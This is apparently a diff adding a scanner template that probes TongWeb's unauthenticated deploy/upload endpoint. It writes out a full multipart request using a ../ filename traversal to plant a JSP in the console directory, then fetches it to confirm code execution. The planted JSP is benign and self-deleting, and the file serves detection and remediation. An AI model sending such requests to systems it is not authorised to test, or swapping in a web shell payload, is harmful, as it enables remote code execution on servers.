@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-tongweb-deploy-upload
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: "/heimdall/deploy/upload?method=upload"
+    Headers: "Content-Type: multipart/form-data; boundary=----WebKitFormBoundary8UaANmWAgM4BqBSs"
+    PostData: "------WebKitFormBoundary8UaANmWAgM4BqBSs\r\nContent-Disposition: form-data; name=\"file\"; filename=\"../../applications/console/css/ts4tw.jsp\"\r\n\r\n<%\r\nout.println(\"ts7f3a9c2e8b1d4p6\");\r\nnew java.io.File(application.getRealPath(request.getServletPath())).delete();\r\n%>\r\n------WebKitFormBoundary8UaANmWAgM4BqBSs--\r\n"
+    AdditionalParams: ''
+    Remark: "filename 目录穿越把 JSP 写入 console 应用静态目录"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/console/css/ts4tw.jsp"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取落盘 JSP，验证代码被执行"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "ts7f3a9c2e8b1d4p6"
+    Logic: "and"
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 82
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [java]
+Tags: [upload, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "东方通 TongWeb 控制台 deploy/upload 任意文件上传（探测版）"
+    Description: |
+      东方通 TongWeb 应用管理 /heimdall/deploy/upload 接口未鉴权，multipart filename 支持 ../ 目录穿越，可将 JSP 写入 applications/console 静态资源目录并被解析。
+      判定依据（两步取回验证）：第 1 步上传仅打印固定标记 ts7f3a9c2e8b1d4p6 且自删除的 JSP，第 2 步 GET /console/css/ts4tw.jsp；只有 JSP 真被解析执行才命中，文件随后被自动清理。
+    Solution: |
+      升级 TongWeb 至官方修复版本；对控制台上传接口加鉴权并过滤 filename 路径穿越。
+  en:
+    Name: "TongWeb Console deploy/upload Arbitrary File Upload (Probe)"
+    Description: |
+      The unauthenticated /heimdall/deploy/upload endpoint of TongWeb accepts ../ in multipart filenames, letting an attacker drop a JSP into the applications/console static directory where it gets parsed.
+      Detection (two-step fetch-back): step 1 uploads a JSP that only prints the marker ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs /console/css/ts4tw.jsp; a hit requires actual JSP execution, and the file is cleaned up afterwards.
+    Solution: |
+      Upgrade TongWeb; authenticate the console upload endpoint and filter traversal in filenames.
